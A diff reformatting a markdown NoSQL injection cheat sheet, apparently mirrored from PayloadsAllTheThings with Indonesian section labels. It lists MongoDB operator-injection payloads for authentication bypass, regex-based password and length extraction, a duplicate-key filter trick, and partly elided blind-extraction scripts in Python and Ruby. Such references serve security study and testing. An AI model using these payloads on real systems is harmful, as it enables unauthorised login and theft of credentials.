@@ -1,42 +1,44 @@
 # NoSQL Injection
 
-Source page: https://hexbrainai.com/payloads/NoSQL%20Injection
+---
 
-## Overview
+> Kategori: **Injection & Parsing** · Total Bab: **11** · Sumber: https://hexbrainai.com/payloads/NoSQL%20Injection
+
+---
+
+## 1. Overview
 
 > NoSQL databases provide looser consistency restrictions than traditional SQL databases. By requiring fewer relational constraints and consistency checks, NoSQL databases often offer performance and scaling benefits. Yet these databases are still potentially vulnerable to injection attacks, even if they aren't using the traditional SQL syntax.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#nosql-injection
 
-## Tools
+---
 
-- codingo/NoSQLmap - Automated NoSQL database enumeration and web application exploitation tool
-- digininja/nosqlilab - A lab for playing with NoSQL Injection
-- matrix/Burp-NoSQLiScanner - This extension provides a way to discover NoSQL injection vulnerabilities.
+## 2. Tools
 
-Sources:
+- [codingo/NoSQLmap](https://github.com/codingo/NoSQLMap) - Automated NoSQL database enumeration and web application exploitation tool
+- [digininja/nosqlilab](https://github.com/digininja/nosqlilab) - A lab for playing with NoSQL Injection
+- [matrix/Burp-NoSQLiScanner](https://github.com/matrix/Burp-NoSQLiScanner) - This extension provides a way to discover NoSQL injection vulnerabilities.
+
+**Referensi:**
 - https://github.com/codingo/NoSQLMap
 - https://github.com/digininja/nosqlilab
 - https://github.com/matrix/Burp-NoSQLiScanner
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#tools
 
-## Methodology
+---
 
-NoSQL injection occurs when an attacker manipulates queries by injecting malicious input into a NoSQL database query. Unlike SQL injection, NoSQL injection often exploits JSON-based queries and operators like
-$ne
-,
-$gt
-,
-$regex
-, or
-$where
-in MongoDB.
+## 3. Methodology
 
-Sources:
+NoSQL injection occurs when an attacker manipulates queries by injecting malicious input into a NoSQL database query. Unlike SQL injection, NoSQL injection often exploits JSON-based queries and operators like `$ne`, `$gt`, `$regex`, or `$where` in MongoDB.
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#methodology
 
-## Methodology > Operator Injection
+---
+
+## 4. Methodology > Operator Injection
 
 | Operator | Description |
 | --- | --- |
@@ -48,110 +50,114 @@ Sources:
 
 Example: A web application has a product search feature
 
-javascript
-Copy
-
-```
+```javascript
 db.products.find({ "price": userInput })
 ```
 
-An attacker can inject a NoSQL query:
-{ "$gt": 0 }
-.
+An attacker can inject a NoSQL query: `{ "$gt": 0 }`.
 
-javascript
-Copy
-
-```
+```javascript
 db.products.find({ "price": { "$gt": 0 } })
 ```
 
 Instead of returning a specific product, the database returns all products with a price greater than zero, leaking data.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#operator-injection
 
-## Methodology > Authentication Bypass
+---
 
-Basic authentication bypass using not equal (
-$ne
-) or greater (
-$gt
-)
+## 5. Methodology > Authentication Bypass
 
-- HTTP data ps1 4 lines Copy 1 2 3 4 username[$ne]=toto&password[$ne]=toto login[$regex]=a.*&pass[$ne]=lol login[$gt]=admin&login[$lt]=test&pass[$ne]=1 login[$nin][]=admin&login[$nin][]=test&pass[$ne]=toto
-- JSON data json 4 lines Copy 1 2 3 4 { "username" : { "$ne" : null } , "password" : { "$ne" : null } } { "username" : { "$ne" : "foo" } , "password" : { "$ne" : "bar" } } { "username" : { "$gt" : undefined } , "password" : { "$gt" : undefined } } { "username" : { "$gt" : "" } , "password" : { "$gt" : "" } }
+Basic authentication bypass using not equal (`$ne`) or greater (`$gt`)
 
-Sources:
+- HTTP data
+  ```shell
+  username[$ne]=toto&password[$ne]=toto
+  login[$regex]=a.*&pass[$ne]=lol
+  login[$gt]=admin&login[$lt]=test&pass[$ne]=1
+  login[$nin][]=admin&login[$nin][]=test&pass[$ne]=toto
+  ```
+- JSON data
+  ```json
+  {"username": {"$ne": null}, "password": {"$ne": null}}
+  {"username": {"$ne": "foo"}, "password": {"$ne": "bar"}}
+  {"username": {"$gt": undefined}, "password": {"$gt": undefined}}
+  {"username": {"$gt":""}, "password": {"$gt":""}}
+  ```
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#authentication-bypass
 
-## Methodology > Extract Length Information
+---
+
+## 6. Methodology > Extract Length Information
 
 Inject a payload using the $regex operator. The injection will work when the length is correct.
 
-ps1
-2 lines
-Copy
-
-```
+```shell
 username[$ne]=toto&password[$regex]=.{1}
 username[$ne]=toto&password[$regex]=.{3}
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#extract-length-information
 
-## Methodology > Extract Data Information
+---
 
-Extract data with "
-$regex
-" query operator.
+## 7. Methodology > Extract Data Information
 
-- HTTP data ps1 6 lines Copy 1 2 3 4 5 6 username[$ne]=toto&password[$regex]=m.{2} username[$ne]=toto&password[$regex]=md.{1} username[$ne]=toto&password[$regex]=mdp username[$ne]=toto&password[$regex]=m.* username[$ne]=toto&password[$regex]=md.*
-- JSON data json 3 lines Copy 1 2 3 { "username" : { "$eq" : "admin" } , "password" : { "$regex" : "^m" } } { "username" : { "$eq" : "admin" } , "password" : { "$regex" : "^md" } } { "username" : { "$eq" : "admin" } , "password" : { "$regex" : "^mdp" } }
+Extract data with "`$regex`" query operator.
 
-Extract data with "
-$in
-" query operator.
+- HTTP data
+  ```shell
+  username[$ne]=toto&password[$regex]=m.{2}
+  username[$ne]=toto&password[$regex]=md.{1}
+  username[$ne]=toto&password[$regex]=mdp
+  
+  username[$ne]=toto&password[$regex]=m.*
+  username[$ne]=toto&password[$regex]=md.*
+  ```
+- JSON data
+  ```json
+  {"username": {"$eq": "admin"}, "password": {"$regex": "^m" }}
+  {"username": {"$eq": "admin"}, "password": {"$regex": "^md" }}
+  {"username": {"$eq": "admin"}, "password": {"$regex": "^mdp" }}
+  ```
 
-json
-Copy
+Extract data with "`$in`" query operator.
 
-```
+```json
 {"username":{"$in":["Admin", "4dm1n", "admin", "root", "administrator"]},"password":{"$gt":""}}
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#extract-data-information
 
-## Methodology > WAF and Filters
+---
 
-Remove pre-condition
-:
+## 8. Methodology > WAF and Filters
+
+**Remove pre-condition**:
 
 In MongoDB, if a document contains duplicate keys, only the last occurrence of the key will take precedence.
 
-javascript
-Copy
-
-```
+```javascript
 {"id":"10", "id":"100"} 
 ```
 
 In this case, the final value of "id" will be "100".
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#waf-and-filters
 
-## Blind NoSQL > POST with JSON Body
+---
+
+## 9. Blind NoSQL > POST with JSON Body
 
 Python script:
 
-python
-19 lines
-Copy
-
-```
+```python
 import requests
 import urllib3
 import string
@@ -173,18 +179,16 @@ while True:
                 password += c
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#post-with-json-body
 
-## Blind NoSQL > POST with urlencoded Body
+---
+
+## 10. Blind NoSQL > POST with urlencoded Body
 
 Python script:
 
-python
-19 lines
-Copy
-
-```
+```python
 import requests
 import urllib3
 import string
@@ -206,18 +210,16 @@ while True:
                 password += c
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#post-with-urlencoded-body
 
-## Blind NoSQL > GET
+---
+
+## 11. Blind NoSQL > GET
 
 Python script:
 
-python
-18 lines
-Copy
-
-```
+```python
 import requests
 import urllib3
 import string
@@ -240,11 +242,7 @@ while True:
 
 Ruby script:
 
-ruby
-22 lines
-Copy
-
-```
+```ruby
 require 'httpx'
 
 username = 'admin'
@@ -269,5 +267,5 @@ while true
 end
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/NoSQL%20Injection/README.md#get
